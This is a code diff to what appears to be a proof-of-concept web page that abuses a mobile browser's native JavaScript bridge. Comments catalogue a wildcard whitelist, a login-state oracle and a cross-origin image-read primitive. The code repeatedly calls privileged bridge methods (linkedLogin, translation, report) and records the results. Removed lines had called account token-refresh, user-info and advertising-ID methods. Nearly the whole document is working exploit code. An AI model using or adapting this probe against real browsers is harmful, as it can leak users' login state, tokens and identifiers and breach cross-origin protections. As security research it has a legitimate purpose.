@@ -36,7 +36,13 @@ body{font-family:sans-serif;text-align:center;padding-top:60px;background:#f5f5f
 var RACE_URL = new URL('./race.html', location.href).href;
 var LATE_ROUNDS = [9000, 12000, 15000, 18000]; /* 晚场保险轮询时刻(ms) */
 
-/* 与race.html的payload保持一致（改需同步） */
+/* 与race.html的payload保持一致（改需同步）
+ * v3.2探测面：通配符白名单服务（preset `*.*`对所有域名开放）
+ *   linkedLogin.isLogin —— 登录态预言机（NO_LOGIN vs NOT_IN_WHITELIST错误码不同）
+ *   linkedLogin.login   —— 云控clientId+域名白名单
+ *   translation.*       —— 窗口级token门（getImageInfo=跨源图片读取原语）
+ *   report.eventReport  —— 配置写的是browser.eventReport，插件服务名却是report（配置错位）
+ *   app.getPluginList   —— sanity（上轮已实证真执行） */
 function WIN_PAYLOAD() {
   if (window.__H016_DONE) { return; }
   window.__H016_DONE = 1;
@@ -48,7 +54,7 @@ function WIN_PAYLOAD() {
   window.hwbr.callbackFromNative = function (payload, success, code, content, keep) {
     try {
       var v = (typeof content === 'string') ? content : JSON.stringify(content);
-      if (v && v.length > 220) { v = v.substring(0, 220) + '...(' + v.length + ' chars)'; }
+      if (v && v.length > 260) { v = v.substring(0, 260) + '...(' + v.length + ' chars)'; }
       R[payload] = v;
     } catch (e) { R[payload] = String(content); }
   };
@@ -62,15 +68,17 @@ function WIN_PAYLOAD() {
   var tried = 0;
   var timer = setInterval(function () {
     tried++;
+    call('p_ll_islogin_' + tried, 'linkedLogin', 'isLogin',
+      { clientId: 'H016probe' });
+    call('p_ll_login_' + tried, 'linkedLogin', 'login',
+      { clientId: 'H016probe', redirectUri: 'https://h016.invalid/cb', scope: 'profile', state: 'H016' });
+    call('p_tr_text_' + tried, 'translation', 'translateLanguage',
+      [JSON.stringify({ token: 'H016probe', originContent: ['hello world'], dstLanguage: 'zh', id: 1 })]);
+    call('p_tr_img_' + tried, 'translation', 'getImageInfo',
+      [JSON.stringify({ token: 'H016probe', originImageInfo: { imageId: 'p1', imageUrl: 'https://www.huawei.com/favicon.ico' } })]);
+    call('p_rp_event_' + tried, 'report', 'eventReport',
+      [JSON.stringify({ eventName: 'H016', version: 1, info: { u: 'action_page_translate_end' } })]);
     call('p_plugins_' + tried, 'app', 'getPluginList', []);
-    call('p_userinfo_' + tried, 'account', 'getUserInfo', []);
-    call('p_refreshst_' + tried, 'account', 'refreshST', ['', '0088020001']);
-    call('p_refreshat_' + tried, 'account', 'refreshAT', []);
-    call('p_clientinfo_' + tried, 'browser', 'getClientInfo', []);
-    call('p_oaid_' + tried, 'browser', 'getOaid', [{}]);
-    call('p_appstatus_' + tried, 'browser', 'getAppStatus',
-      [[{ packageName: 'com.huawei.hmos.browser' }]]);
-    call('p_mcplogin_' + tried, 'mcpAccount', 'hasLogin', []);
     if (tried >= 4) { clearInterval(timer); }
   }, 500);
 
